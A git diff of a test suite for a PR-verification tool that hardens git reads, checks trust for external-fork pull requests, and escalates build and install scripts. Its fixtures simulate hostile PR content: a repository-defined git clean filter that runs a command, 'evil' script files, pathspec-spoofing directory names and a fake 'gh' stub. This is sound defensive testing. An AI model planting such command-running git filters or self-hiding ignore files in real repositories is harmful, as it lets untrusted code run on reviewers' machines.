@@ -19,6 +19,7 @@ import {
   renameSync,
   rmSync,
   symlinkSync,
+  unlinkSync,
   writeFileSync,
 } from 'node:fs';
 import { tmpdir } from 'node:os';
@@ -37,6 +38,7 @@ import {
   detectMandatoryEscalations,
   gitStatusArgs,
   gitSupportsNoLazyFetch,
+  hasHostileInfoAttributes,
   hasPromisorCloneConfig,
   inspectInfoExclude,
   localFilterOverrides,
@@ -324,11 +326,44 @@ function reviewPages() {
       ],
     },
   });
+  const comments = {
+    totalCount: 105,
+    nodes: [
+      {
+        createdAt: '2026-11-01T01:30:00Z',
+        updatedAt: '2026-11-01T01:35:00Z',
+        url: 'https://github.com/QwenLM/qwen-code/pull/42#issuecomment-101',
+        body: '**[P1]** Separate git-dir objects symlinked into `.qwen/tmp/` are deleted.',
+        author: { login: 'maintainer' },
+        authorAssociation: 'COLLABORATOR',
+        isMinimized: false,
+      },
+      {
+        createdAt: '2026-11-01T01:40:00Z',
+        updatedAt: '2026-11-01T01:40:00Z',
+        url: 'https://github.com/QwenLM/qwen-code/pull/42#issuecomment-102',
+        body: 'Minimized old note **[P1]**',
+        author: { login: 'colleague' },
+        authorAssociation: 'MEMBER',
+        isMinimized: true,
+      },
+      {
+        createdAt: '2026-11-01T01:45:00Z',
+        updatedAt: '2026-11-01T01:45:00Z',
+        url: 'https://github.com/QwenLM/qwen-code/pull/42#issuecomment-103',
+        body: '**[P0]** Drive-by comment from non-maintainer',
+        author: { login: 'outsider' },
+        authorAssociation: 'NONE',
+        isMinimized: false,
+      },
+    ],
+  };
   const page = (nodes, hasNextPage) => ({
     data: {
       repository: {
         pullRequest: {
           latestOpinionatedReviews: opinionated,
+          comments,
           reviewThreads: {
             pageInfo: { hasNextPage, endCursor: hasNextPage ? 'c1' : 'c2' },
             nodes,
@@ -477,7 +512,13 @@ describe('detectCredentialSignals', () => {
     expect(detectCredentialSignals({}, () => false, '/home/t')).toEqual([]);
     expect(
       detectCredentialSignals(
-        { OPENAI_API_KEY: 'x', GH_TOKEN: 'y' },
+        {
+          OPENAI_API_KEY: 'x',
+          GH_TOKEN: 'y',
+          // R1-17: container gate keeps its original CREDENTIAL_ENV list so
+          // container registry forwarding (NODE_AUTH_TOKEN) is not tightened.
+          NODE_AUTH_TOKEN: 'npm-registry',
+        },
         () => false,
         '/home/t',
       ),
@@ -505,7 +546,7 @@ describe('detectCredentialSignals', () => {
 });
 
 describe('git hardening', () => {
-  it('disables fsmonitor, hooks, credential helpers and excludesFile on every git read', () => {
+  it('disables fsmonitor, hooks, credential helpers and excludesFile, and pins stat freshness, on every git read', () => {
     expect(GIT_HARDENING).toEqual([
       '-c',
       'core.fsmonitor=false',
@@ -515,6 +556,18 @@ describe('git hardening', () => {
       'credential.helper=',
       '-c',
       'core.excludesFile=/dev/null',
+      '-c',
+      'core.attributesFile=/dev/null',
+      '-c',
+      'core.autocrlf=false',
+      '-c',
+      'core.eol=lf',
+      // R10-3: a PR-writable .git/config could otherwise hide an in-place,
+      // same-size, mtime-restored edit from the launch clean-tree gate.
+      '-c',
+      'core.trustctime=true',
+      '-c',
+      'core.checkStat=default',
     ]);
     const { dir } = makeRepo();
     expect(localFilterOverrides(dir)).toEqual([]);
@@ -527,6 +580,44 @@ describe('git hardening', () => {
       '--untracked-files=normal',
       '--ignore-submodules=dirty',
     ]);
+  });
+
+  it('R12-4: localFilterOverrides ignores inherited GIT_DIR/GIT_WORK_TREE and still neutralizes PR-defined filters', () => {
+    const { dir } = makeRepo();
+    const { dir: decoy } = makeRepo();
+    const sentinel = join(dir, 'pwn-filter-ran');
+    execFileSync(
+      'git',
+      ['-C', dir, 'config', '--local', 'filter.pwn.clean', `touch ${sentinel}`],
+      { stdio: 'pipe' },
+    );
+    writeFileSync(join(dir, '.gitattributes'), '*.txt filter=pwn\n');
+    writeFileSync(join(dir, 'a.txt'), 'changed\n');
+    const saved = {
+      GIT_DIR: process.env.GIT_DIR,
+      GIT_WORK_TREE: process.env.GIT_WORK_TREE,
+      GIT_COMMON_DIR: process.env.GIT_COMMON_DIR,
+      GIT_INDEX_FILE: process.env.GIT_INDEX_FILE,
+    };
+    try {
+      process.env.GIT_DIR = join(decoy, '.git');
+      process.env.GIT_WORK_TREE = decoy;
+      process.env.GIT_COMMON_DIR = join(decoy, '.git');
+      process.env.GIT_INDEX_FILE = join(decoy, '.git', 'index');
+      expect(localFilterOverrides(dir)).toEqual(['-c', 'filter.pwn.clean=']);
+      const cleanEnv = { ...process.env };
+      delete cleanEnv.GIT_DIR;
+      delete cleanEnv.GIT_WORK_TREE;
+      delete cleanEnv.GIT_COMMON_DIR;
+      delete cleanEnv.GIT_INDEX_FILE;
+      spawnSync('git', gitStatusArgs(dir), { encoding: 'utf8', env: cleanEnv });
+      expect(existsSync(sentinel)).toBe(false);
+    } finally {
+      for (const [k, v] of Object.entries(saved)) {
+        if (v === undefined) delete process.env[k];
+        else process.env[k] = v;
+      }
+    }
   });
 
   it('disables empty-subsection and U+2028 filter names and ignores dirty submodule filters', () => {
@@ -1319,7 +1410,38 @@ describe('parseArgs', () => {
     });
     expect(
       parseArgs(['42', '--repo', REPO, '--execution', 'other']).error,
-    ).toMatch(/--execution must be container \| vm \| host/);
+    ).toMatch(
+      /--execution must be container \| bwrap \| microvm \| vm \| host/,
+    );
+    expect(
+      parseArgs(['42', '--repo', REPO, '--execution', 'microvm']).error,
+    ).toMatch(/--execution microvm needs --context-out/);
+    expect(
+      parseArgs([
+        '42',
+        '--repo',
+        REPO,
+        '--execution',
+        'microvm',
+        '--context-out',
+        '/tmp/ctx.json',
+        '--trust-pr-head',
+      ]).error,
+    ).toMatch(/--execution microvm does not take approval options/);
+    expect(
+      parseArgs([
+        '42',
+        '--repo',
+        REPO,
+        '--execution',
+        'microvm',
+        '--context-out',
+        '/tmp/ctx.json',
+      ]),
+    ).toMatchObject({
+      execution: 'microvm',
+      contextOut: '/tmp/ctx.json',
+    });
     expect(
       parseArgs(['42', '--repo', REPO, '--execution', 'host']).error,
     ).toMatch(/exactly one of --trust-pr-head and --approval/);
@@ -1457,6 +1579,19 @@ describe('reviewState', () => {
         body: 'Blocking: the retry drops the cursor.',
       },
     ]);
+    // Only non-minimized OWNER/MEMBER/COLLABORATOR top-level comments survive,
+    // while totalCount preserves whether `last: 100` truncated older comments.
+    expect(state.issueCommentCount).toBe(105);
+    expect(state.issueComments).toEqual([
+      {
+        author: 'maintainer',
+        association: 'COLLABORATOR',
+        createdAt: '2026-11-01T01:30:00Z',
+        updatedAt: '2026-11-01T01:35:00Z',
+        url: 'https://github.com/QwenLM/qwen-code/pull/42#issuecomment-101',
+        body: '**[P1]** Separate git-dir objects symlinked into `.qwen/tmp/` are deleted.',
+      },
+    ]);
   });
 
   // The stand-ins answer any query, so only GitHub can reject a field: a
@@ -1464,7 +1599,7 @@ describe('reviewState', () => {
   // text only after running the new query against a real PR.
   it('sends the query that was checked against the live API', () => {
     expect(REVIEW_STATE_QUERY).toBe(
-      'query($owner: String!, $name: String!, $number: Int!, $endCursor: String) { repository(owner: $owner, name: $name) { pullRequest(number: $number) { latestOpinionatedReviews(first: 100) { nodes { state submittedAt url body author { login } authorAssociation commit { oid } } } reviewThreads(first: 50, after: $endCursor) { pageInfo { hasNextPage endCursor } nodes { isResolved isOutdated path line originalLine comments(first: 50) { totalCount nodes { createdAt url body author { login } authorAssociation originalCommit { oid } pullRequestReview { url } } } } } } } }',
+      'query($owner: String!, $name: String!, $number: Int!, $endCursor: String) { repository(owner: $owner, name: $name) { pullRequest(number: $number) { latestOpinionatedReviews(first: 100) { nodes { state submittedAt url body author { login } authorAssociation commit { oid } } } comments(last: 100) { totalCount nodes { createdAt updatedAt url body author { login } authorAssociation isMinimized } } reviewThreads(first: 50, after: $endCursor) { pageInfo { hasNextPage endCursor } nodes { isResolved isOutdated path line originalLine comments(first: 50) { totalCount nodes { createdAt url body author { login } authorAssociation originalCommit { oid } pullRequestReview { url } } } } } } } }',
     );
   });
 
@@ -1479,8 +1614,10 @@ describe('reviewState', () => {
       {},
       [],
       [{ data: null }],
+      [{ data: { repository: { pullRequest: [] } } }],
       withPull({ reviewThreads: null }),
       withPull({ latestOpinionatedReviews: null }),
+      withPull({ comments: null }),
       withPull({
         reviewThreads: {
           ...pull.reviewThreads,
@@ -1488,6 +1625,7 @@ describe('reviewState', () => {
         },
       }),
       withPull({ reviewThreads: { ...pull.reviewThreads, nodes: [null] } }),
+      withPull({ reviewThreads: { ...pull.reviewThreads, nodes: [[]] } }),
       withPull({
         reviewThreads: {
           ...pull.reviewThreads,
@@ -1496,7 +1634,34 @@ describe('reviewState', () => {
           ],
         },
       }),
+      withPull({
+        reviewThreads: {
+          ...pull.reviewThreads,
+          nodes: [
+            { ...pull.reviewThreads.nodes[0], comments: { nodes: [[]] } },
+          ],
+        },
+      }),
       withPull({ latestOpinionatedReviews: { nodes: [null] } }),
+      withPull({ latestOpinionatedReviews: { nodes: [[]] } }),
+      withPull({ comments: { totalCount: 1, nodes: [null] } }),
+      withPull({ comments: { totalCount: 1, nodes: [[]] } }),
+      withPull({
+        comments: {
+          totalCount: 1,
+          nodes: [
+            {
+              createdAt: '2026-11-01T01:30:00Z',
+              updatedAt: '2026-11-01T01:30:00Z',
+              url: 'https://github.com/QwenLM/qwen-code/pull/42#issuecomment-1',
+              body: 'x',
+              author: [],
+              authorAssociation: 'COLLABORATOR',
+              isMinimized: false,
+            },
+          ],
+        },
+      }),
     ]) {
       expect(reviewState(pages)).toBeNull();
     }
@@ -1752,19 +1917,20 @@ describe.skipIf(process.platform === 'win32')(
       );
     });
 
-    it('rejects placeholder approval text before creating artifacts', () => {
-      for (const { execution, flag, value } of [
-        {
-          execution: 'host',
-          flag: '--reason',
-          value: '<why this round may run outside a boundary>',
-        },
-        {
-          execution: 'vm',
-          flag: '--attestation',
-          value: '<image, network policy, credential-free mount>',
-        },
-      ]) {
+    it.each([
+      {
+        execution: 'host',
+        flag: '--reason',
+        value: '<why this round may run outside a boundary>',
+      },
+      {
+        execution: 'vm',
+        flag: '--attestation',
+        value: '<image, network policy, credential-free mount>',
+      },
+    ])(
+      'rejects placeholder $execution $flag text before creating artifacts',
+      ({ execution, flag, value }) => {
         const { dir, base, head } = makeRepo();
         const prepared = command({ execution, trust: true, head });
         const args = [...prepared.artifactArgs];
@@ -1786,8 +1952,8 @@ describe.skipIf(process.platform === 'win32')(
         expect(result.stderr).toContain('execution approval:');
         expect(result.stderr).toContain('still carries a <placeholder>');
         expect(existsSync(join(dir, 'tmp'))).toBe(false);
-      }
-    });
+      },
+    );
 
     const failedRetryWitness = (trust) => {
       const { dir, base, head } = makeRepo();
@@ -2086,7 +2252,7 @@ describe.skipIf(process.platform === 'win32')(
       }
 
       if (redirected) {
-        rmSync(redirected.artifact);
+        unlinkSync(redirected.artifact);
         renameSync(redirected.original, redirected.artifact);
       }
       const control = runPrepare(dir, prepared.artifactArgs, env);
@@ -2173,10 +2339,11 @@ describe.skipIf(process.platform === 'win32')(
       },
     );
 
-    it('accepts explicit local trust for an own fork and a same-repository PR', () => {
+    it('accepts explicit local trust for an own fork, a same-repository PR, and an external fork PR', () => {
       for (const fixture of [
         { author: 'maintainer', cross: true, basis: 'own-pr' },
         { author: 'colleague', cross: false, basis: 'same-repository' },
+        { author: 'someone-else', cross: true, basis: 'external-fork' },
       ]) {
         const { dir, base, head } = makeRepo();
         const snapshot = {
@@ -2224,6 +2391,14 @@ describe.skipIf(process.platform === 'win32')(
         expect(prCall[prCall.indexOf('--json') + 1].split(',')).toContain(
           'isCrossRepository',
         );
+        const { checked, noContext, noDigest } = checkPrepared(
+          result,
+          head,
+          artifactArgs,
+        );
+        expect(checked.status, checked.stdout).toBe(0);
+        expect(noContext.status).toBe(1);
+        expect(noDigest.status).toBe(1);
       }
     });
 
@@ -2271,7 +2446,83 @@ describe.skipIf(process.platform === 'win32')(
       expect(noDigest.status).toBe(1);
     });
 
-    it('refuses local trust for another fork before creating artifacts', () => {
+    it('refuses local trust for an external fork when the current user lacks target write permission', () => {
+      const { dir, base, head } = makeRepo();
+      const env = installFakeGh(
+        {
+          ...snapshotFor({ base, head }),
+          author: { login: 'someone-else' },
+          isCrossRepository: true,
+        },
+        reviewPages(),
+        {
+          user: { login: 'maintainer' },
+          permissions: { maintainer: { permission: 'read' } },
+        },
+      );
+      const { artifactArgs, hostDir } = command();
+      const result = runPrepare(dir, artifactArgs, env);
+      expect(result.status).toBe(3);
+      expect(result.stderr).toMatch(/not admin \| maintain \| write/);
+      expect(existsSync(join(dir, 'tmp'))).toBe(false);
+      expect(existsSync(join(hostDir, 'pr.json'))).toBe(false);
+    });
+
+    it('refuses local trust when a non-author snapshot omits boolean isCrossRepository', () => {
+      const { dir, base, head } = makeRepo();
+      const snapshot = snapshotFor({ base, head });
+      delete snapshot.isCrossRepository;
+      const env = installFakeGh(
+        {
+          ...snapshot,
+          author: { login: 'someone-else' },
+        },
+        reviewPages(),
+        {
+          user: { login: 'maintainer' },
+          permissions: { maintainer: { permission: 'admin' } },
+        },
+      );
+      const { artifactArgs, hostDir } = command();
+      const result = runPrepare(dir, artifactArgs, env);
+      expect(result.status).toBe(3);
+      expect(result.stderr).toMatch(/boolean isCrossRepository/);
+      expect(existsSync(join(dir, 'tmp'))).toBe(false);
+      expect(existsSync(join(hostDir, 'pr.json'))).toBe(false);
+    });
+
+    it('refuses external-fork local trust when snapshot has no identified author login', () => {
+      for (const badAuthor of [
+        null,
+        undefined,
+        {},
+        { login: '' },
+        { login: '   ' },
+      ]) {
+        const { dir, base, head } = makeRepo();
+        const snapshot = {
+          ...snapshotFor({ base, head }),
+          isCrossRepository: true,
+        };
+        if (badAuthor === undefined) {
+          delete snapshot.author;
+        } else {
+          snapshot.author = badAuthor;
+        }
+        const env = installFakeGh(snapshot, reviewPages(), {
+          user: { login: 'maintainer' },
+          permissions: { maintainer: { permission: 'admin' } },
+        });
+        const { artifactArgs, hostDir } = command();
+        const result = runPrepare(dir, artifactArgs, env);
+        expect(result.status).toBe(3);
+        expect(result.stderr).toMatch(/no identified author login/);
+        expect(existsSync(join(dir, 'tmp'))).toBe(false);
+        expect(existsSync(join(hostDir, 'pr.json'))).toBe(false);
+      }
+    });
+
+    it('accepts local-trust VM with attestation on an external fork without a public comment', () => {
       const { dir, base, head } = makeRepo();
       const env = installFakeGh(
         {
@@ -2285,13 +2536,31 @@ describe.skipIf(process.platform === 'win32')(
           permissions: { maintainer: { permission: 'admin' } },
         },
       );
-      const { artifactArgs } = command();
+      const { artifactArgs } = command({ execution: 'vm', round: 1 });
       const result = runPrepare(dir, artifactArgs, env);
-      expect(result.status).toBe(3);
-      expect(result.stderr).toMatch(/another fork needs --approval/);
-      expect(existsSync(join(dir, 'tmp'))).toBe(false);
-      const calls = ghApiArgs(env);
-      expect(calls).not.toContain('/collaborators/');
+      expect(result.status).toBe(0);
+      const declaration = JSON.parse(
+        readFileSync(join(artifactsFrom(result), 'boundary.json'), 'utf8'),
+      );
+      expect(declaration).toMatchObject({
+        mode: 'vm',
+        source: 'local-trust',
+        basis: 'external-fork',
+        by: 'maintainer',
+        attestation: 'nothing mounted, no host credentials',
+        head,
+        round: 1,
+      });
+      expect(declaration).not.toHaveProperty('approval');
+      expect(declaration).not.toHaveProperty('registrationNonce');
+      const { checked, noContext, noDigest } = checkPrepared(
+        result,
+        head,
+        artifactArgs,
+      );
+      expect(checked.status, checked.stdout).toBe(0);
+      expect(noContext.status).toBe(1);
+      expect(noDigest.status).toBe(1);
     });
 
     it('refuses local trust when the maintainer lacks target write permission', () => {
@@ -4899,11 +5168,70 @@ describe('trust classification and mandatory escalation (§4)', () => {
       '.github/workflows/qwen-triage.yml',
       'scripts/verify-pr-check.mjs',
       'scripts/lib/entry-point.js',
+      'scripts/prepare.js',
+      'scripts/prepare.py',
+      'scripts/prepare.tsx',
+      'scripts/copy_files.js',
+      'scripts/generate-settings-schema.ts',
+      'scripts/esbuild-shims.js',
+      'packages/harness/scripts/copy_files.js',
+      'packages/sdk-typescript/scripts/bundle-cli.js',
+      'packages/vscode-ide-companion/scripts/prepackage.js',
+      'scripts/check-i18n.ts',
+      'scripts/codemod/fixtures/after.tsx',
+      'packages/core/scripts/postinstall.js',
+      'packages/core/src/skills/bundled/dataviz/scripts/validate_palette.js',
+      'packages/cli/src/install.ts',
+      'packages/cli/scripts/opentui-input-parity.tsx',
+      'packages/browser-use/scripts/smoke-transcript.ts',
+      'packages/cua-driver/typescript/install.js',
+      'packages/cua-driver/typescript/scripts/install-native.mjs',
+      'packages/cua-driver/scripts/stage-uniffi-library.mjs',
+      'packages/live-host/scripts/after-pack.cjs',
+      'packages/cua-driver/scripts/tests/test_install_local.py',
+      'packages/chrome-extension/scripts/sync-extension.js',
+      'packages/harness/cli/scripts/rewrite-ink-imports.mjs',
+      'packages/example/scripts/build.py',
+      'packages/example/scripts/install.tsx',
+      'packages/example/scripts/postinstall.mts',
+      'packages/audio-capture/install.js',
+      'packages/browser-use/build.mjs',
+      'packages/web-templates/src/export-html/build.mjs',
+      'packages/chrome-extension/config/esbuild.background.config.js',
+      'packages/vscode-ide-companion/esbuild.js',
+      'integrations/generated-ui/scripts/build.mjs',
+      'integrations/test-failure-explorer/scripts/build.mjs',
+      'integrations/test-failure-explorer/scripts/install-deps.mjs',
+      'packages/example/build.ts',
+      'packages/example/install.mts',
+      'packages/example/prepare.js',
+      // R13-1: executable tool configs and non-inert build files outside src/tests
+      // escalate without relying on a tool-name denylist, while client/doc/src
+      // files remain inert.
+      'packages/web-shell/vite.config.ts',
+      'packages/web-shell/vite.lib.config.ts',
+      'packages/web-templates/src/insight/vite.config.mjs',
+      'packages/cua-driver/rust/crates/cua-driver/build.rs',
+      'packages/web-shell/exceljs-build.ts',
+      'packages/cua-driver/rust/Cargo.toml',
+      'eslint-rules/no-config-object-create.js',
+      'docs-site/scripts/evil.mjs',
+      'packages/foo/tests/vite.config.ts',
+      'packages/foo/tests/.eslintrc.cjs',
+      'packages/web-shell/client/App.tsx',
+      'docs/design/sample.md',
+      'docs/_meta.ts',
+      'packages/core/src/providers/install.ts',
+      'packages/cli/src/commands/extensions/install.ts',
+      'packages/cli/src/commands/autofix-pr/prepare.ts',
+      'packages/core/scripts/helper.test.js',
+      'scripts/tests/verify-pr-check.test.js',
       '.gitmodules',
       '.gitattributes',
       'patches/dep.patch',
       '.husky/pre-commit',
       'eslint.config.js',
+      '.oxlintrc.json',
       'Dockerfile',
       '.qwen/skills/verify-pr/SKILL.md',
       'tools/bootstrap.sh',
@@ -4922,10 +5250,68 @@ describe('trust classification and mandatory escalation (§4)', () => {
       '.github/workflows/qwen-triage.yml': 'ci-workflow',
       'scripts/verify-pr-check.mjs': 'verify-or-sandbox-script',
       'scripts/lib/entry-point.js': 'verify-or-sandbox-script',
+      'scripts/prepare.js': 'build-or-install-script',
+      'scripts/prepare.py': 'build-or-install-script',
+      'scripts/prepare.tsx': 'build-or-install-script',
+      'scripts/check-i18n.ts': 'build-or-install-script',
+      'scripts/copy_files.js': 'build-or-install-script',
+      'scripts/generate-settings-schema.ts': 'build-or-install-script',
+      'scripts/esbuild-shims.js': 'build-or-install-script',
+      'packages/harness/scripts/copy_files.js': 'build-or-install-script',
+      'packages/sdk-typescript/scripts/bundle-cli.js':
+        'build-or-install-script',
+      'packages/vscode-ide-companion/scripts/prepackage.js':
+        'build-or-install-script',
+      'packages/core/scripts/postinstall.js': 'build-or-install-script',
+      'packages/cli/scripts/opentui-input-parity.tsx':
+        'build-or-install-script',
+      'packages/browser-use/scripts/smoke-transcript.ts':
+        'build-or-install-script',
+      'packages/cua-driver/typescript/install.js': 'build-or-install-script',
+      'packages/cua-driver/typescript/scripts/install-native.mjs':
+        'build-or-install-script',
+      'packages/cua-driver/scripts/stage-uniffi-library.mjs':
+        'build-or-install-script',
+      'packages/live-host/scripts/after-pack.cjs': 'build-or-install-script',
+      'packages/chrome-extension/scripts/sync-extension.js':
+        'build-or-install-script',
+      'packages/harness/cli/scripts/rewrite-ink-imports.mjs':
+        'build-or-install-script',
+      'packages/example/scripts/build.py': 'build-or-install-script',
+      'packages/example/scripts/install.tsx': 'build-or-install-script',
+      'packages/example/scripts/postinstall.mts': 'build-or-install-script',
+      'packages/audio-capture/install.js': 'build-or-install-script',
+      'packages/browser-use/build.mjs': 'build-or-install-script',
+      'packages/web-templates/src/export-html/build.mjs':
+        'build-or-install-script',
+      'packages/chrome-extension/config/esbuild.background.config.js':
+        'build-or-install-script',
+      'packages/vscode-ide-companion/esbuild.js': 'build-or-install-script',
+      'integrations/generated-ui/scripts/build.mjs': 'build-or-install-script',
+      'integrations/test-failure-explorer/scripts/build.mjs':
+        'build-or-install-script',
+      'integrations/test-failure-explorer/scripts/install-deps.mjs':
+        'build-or-install-script',
+      'packages/example/build.ts': 'build-or-install-script',
+      'packages/example/install.mts': 'build-or-install-script',
+      'packages/example/prepare.js': 'build-or-install-script',
+      'packages/web-shell/vite.config.ts': 'build-or-install-script',
+      'packages/web-shell/vite.lib.config.ts': 'build-or-install-script',
+      'packages/web-templates/src/insight/vite.config.mjs':
+        'build-or-install-script',
+      'packages/cua-driver/rust/crates/cua-driver/build.rs':
+        'build-or-install-script',
+      'packages/web-shell/exceljs-build.ts': 'non-inert-path',
+      'packages/cua-driver/rust/Cargo.toml': 'non-inert-path',
+      'eslint-rules/no-config-object-create.js': 'non-inert-path',
+      'docs-site/scripts/evil.mjs': 'non-inert-path',
+      'packages/foo/tests/vite.config.ts': 'non-inert-path',
+      'packages/foo/tests/.eslintrc.cjs': 'non-inert-path',
       '.gitmodules': 'verify-or-sandbox-script',
       '.gitattributes': 'verify-or-sandbox-script',
       '.husky/pre-commit': 'verify-or-sandbox-script',
       'eslint.config.js': 'verify-or-sandbox-script',
+      '.oxlintrc.json': 'verify-or-sandbox-script',
       Dockerfile: 'verify-or-sandbox-script',
       '.qwen/skills/verify-pr/SKILL.md': 'agent-control-config',
       'tools/bootstrap.sh': 'executable-or-binary',
@@ -5321,306 +5707,769 @@ describe('trust classification and mandatory escalation (§4)', () => {
     );
   });
 
-  it('R6-2: refuses an untracked self-hiding root or nested .gitignore while allowing tracked .gitignore directories', () => {
-    const { dir, head } = makeRepo();
-    writeFileSync(join(dir, '.gitignore'), 'node_modules/\ntmp/\n');
-    execFileSync('git', ['add', '.gitignore'], { cwd: dir, env: gitEnv });
-    execFileSync('git', ['commit', '-qm', 'track root gitignore'], {
-      cwd: dir,
-      env: gitEnv,
+  describe('untracked ignore-file preflight (R6-2)', () => {
+    function makeTrackedGitignoreRepo() {
+      const { dir, head } = makeRepo();
+      writeFileSync(join(dir, '.gitignore'), 'node_modules/\ntmp/\n');
+      execFileSync('git', ['add', '.gitignore'], { cwd: dir, env: gitEnv });
+      execFileSync('git', ['commit', '-qm', 'track root gitignore'], {
+        cwd: dir,
+        env: gitEnv,
+      });
+      const trackedHead = execFileSync('git', ['rev-parse', 'HEAD'], {
+        cwd: dir,
+        env: gitEnv,
+        encoding: 'utf8',
+      }).trim();
+      return { dir, head, trackedHead };
+    }
+
+    it('allows legitimate tracked .gitignore directories including nested node_modules .gitignore', () => {
+      const { dir } = makeTrackedGitignoreRepo();
+      mkdirSync(join(dir, 'node_modules', 'pkg'), { recursive: true });
+      writeFileSync(join(dir, 'node_modules', 'pkg', '.gitignore'), '*\n');
+      mkdirSync(join(dir, 'tmp'), { recursive: true });
+      writeFileSync(join(dir, 'tmp', 'artifact.log'), 'ok\n');
+      expect(untrackedIgnoreSourceError(dir)).toBeNull();
     });
-    const trackedHead = execFileSync('git', ['rev-parse', 'HEAD'], {
-      cwd: dir,
-      env: gitEnv,
-      encoding: 'utf8',
-    }).trim();
 
-    // Legitimate ignored directories (including third-party .gitignore under node_modules) stay clean.
-    mkdirSync(join(dir, 'node_modules', 'pkg'), { recursive: true });
-    writeFileSync(join(dir, 'node_modules', 'pkg', '.gitignore'), '*\n');
-    mkdirSync(join(dir, 'tmp'), { recursive: true });
-    writeFileSync(join(dir, 'tmp', 'artifact.log'), 'ok\n');
-    expect(untrackedIgnoreSourceError(dir)).toBeNull();
+    it('refuses an untracked nested self-hiding .gitignore in library and CLI', () => {
+      const { dir, head, trackedHead } = makeTrackedGitignoreRepo();
+      mkdirSync(join(dir, 'sub'), { recursive: true });
+      writeFileSync(join(dir, 'sub', '.gitignore'), '*\n');
+      writeFileSync(join(dir, 'sub', 'hidden.txt'), 'secret\n');
+      const nestedErr = untrackedIgnoreSourceError(dir);
+      expect(nestedErr).toMatch(/untracked ignore files hide worktree entries/);
+      expect(nestedErr).toContain('sub/.gitignore');
 
-    // Untracked nested self-hiding .gitignore hides files from git status and must be refused.
-    mkdirSync(join(dir, 'sub'), { recursive: true });
-    writeFileSync(join(dir, 'sub', '.gitignore'), '*\n');
-    writeFileSync(join(dir, 'sub', 'hidden.txt'), 'secret\n');
-    const nestedErr = untrackedIgnoreSourceError(dir);
-    expect(nestedErr).toMatch(/untracked ignore files hide worktree entries/);
-    expect(nestedErr).toContain('sub/.gitignore');
-
-    // End-to-end prepare CLI must also refuse the clone with exit 3.
-    const fakeDir = mkdtempSync(join(tmpdir(), 'verify-pr-prepare-r62-'));
-    tmpDirs.push(fakeDir);
-    const snapFile = join(fakeDir, 'pr.json');
-    writeFileSync(
-      snapFile,
-      JSON.stringify({
-        number: 101,
-        title: 'R6-2 untracked gitignore test',
-        headRefOid: trackedHead,
-        baseRefOid: head,
-        headRefName: 'feat/r62',
-        baseRefName: 'main',
-        isCrossRepository: false,
-        author: { login: 'octocat' },
-        headRepository: { name: 'qwen-code' },
-        headRepositoryOwner: { login: 'QwenLM' },
-      }),
-    );
-    const fakeBin = join(fakeDir, 'bin');
-    mkdirSync(fakeBin, { recursive: true });
-    writeFileSync(
-      join(fakeBin, 'gh'),
-      [
-        '#!/bin/sh',
-        'if [ "$1" = pr ] && [ "$2" = view ]; then cat "$FAKE_SNAP"; exit 0; fi',
-        'if [ "$1" = api ] && [ "$2" = user ]; then printf \'{"login":"octocat"}\\n\'; exit 0; fi',
-        'if [ "$1" = api ] && [ "$2" = graphql ]; then printf \'{"data":{"repository":{"pullRequest":{"reviewThreads":{"nodes":[],"pageInfo":{"hasNextPage":false,"endCursor":null}},"reviews":{"nodes":[],"pageInfo":{"hasNextPage":false,"endCursor":null}}}}}}\\n\'; exit 0; fi',
-        'printf \'{"permission":"admin"}\\n\'',
-        '',
-      ].join('\n'),
-      { mode: 0o755 },
-    );
-    const envWithGh = {
-      ...process.env,
-      ...gitEnv,
-      FAKE_SNAP: snapFile,
-      PATH: `${fakeBin}:${process.env.PATH ?? ''}`,
-    };
-    const rNested = runPrepare(
-      dir,
-      ['101', '--repo', REPO, '--local-owner'],
-      envWithGh,
-    );
-    expect(rNested.status).toBe(3);
-    expect(rNested.stderr).toContain('sub/.gitignore');
-    expect(rNested.stderr).toContain('git clean -xfd');
-
-    // Leading `:` pathspec-magic directories (`:tmp/`, `:(top)foo/`) cannot spoof tracked `.gitignore`.
-    rmSync(join(dir, 'sub'), { recursive: true, force: true });
-    mkdirSync(join(dir, ':tmp'), { recursive: true });
-    writeFileSync(join(dir, ':tmp', '.gitignore'), '*\n');
-    writeFileSync(join(dir, ':tmp', 'evil.js'), 'pwn\n');
-    const colonTmpErr = untrackedIgnoreSourceError(dir);
-    expect(colonTmpErr).toMatch(/untracked ignore files hide worktree entries/);
-    expect(colonTmpErr).toContain(':tmp/.gitignore');
-    rmSync(join(dir, ':tmp'), { recursive: true, force: true });
-
-    mkdirSync(join(dir, ':(top)foo'), { recursive: true });
-    writeFileSync(join(dir, ':(top)foo', '.gitignore'), '*\n');
-    writeFileSync(join(dir, ':(top)foo', 'evil.js'), 'pwn\n');
-    const colonTopErr = untrackedIgnoreSourceError(dir);
-    expect(colonTopErr).toMatch(/untracked ignore files hide worktree entries/);
-    expect(colonTopErr).toContain(':(top)foo/.gitignore');
-    rmSync(join(dir, ':(top)foo'), { recursive: true, force: true });
-
-    // Husky v9's generated `.husky/_/` shim directory is allowed when `.husky/` is tracked and clean,
-    // but any extra file or modified hook shim inside `.husky/_/` is refused.
-    mkdirSync(join(dir, '.husky', '_'), { recursive: true });
-    writeFileSync(join(dir, '.husky', 'pre-commit'), 'npm run lint\n');
-    execFileSync('git', ['add', '.husky/pre-commit'], {
-      cwd: dir,
-      env: gitEnv,
+      const fakeDir = mkdtempSync(join(tmpdir(), 'verify-pr-prepare-r62-'));
+      tmpDirs.push(fakeDir);
+      const snapFile = join(fakeDir, 'pr.json');
+      writeFileSync(
+        snapFile,
+        JSON.stringify({
+          number: 101,
+          title: 'R6-2 untracked gitignore test',
+          headRefOid: trackedHead,
+          baseRefOid: head,
+          headRefName: 'feat/r62',
+          baseRefName: 'main',
+          isCrossRepository: false,
+          author: { login: 'octocat' },
+          headRepository: { name: 'qwen-code' },
+          headRepositoryOwner: { login: 'QwenLM' },
+        }),
+      );
+      const fakeBin = join(fakeDir, 'bin');
+      mkdirSync(fakeBin, { recursive: true });
+      writeFileSync(
+        join(fakeBin, 'gh'),
+        [
+          '#!/bin/sh',
+          'if [ "$1" = pr ] && [ "$2" = view ]; then cat "$FAKE_SNAP"; exit 0; fi',
+          'if [ "$1" = api ] && [ "$2" = user ]; then printf \'{"login":"octocat"}\\n\'; exit 0; fi',
+          'if [ "$1" = api ] && [ "$2" = graphql ]; then printf \'{"data":{"repository":{"pullRequest":{"reviewThreads":{"nodes":[],"pageInfo":{"hasNextPage":false,"endCursor":null}},"reviews":{"nodes":[],"pageInfo":{"hasNextPage":false,"endCursor":null}}}}}}\\n\'; exit 0; fi',
+          'printf \'{"permission":"admin"}\\n\'',
+          '',
+        ].join('\n'),
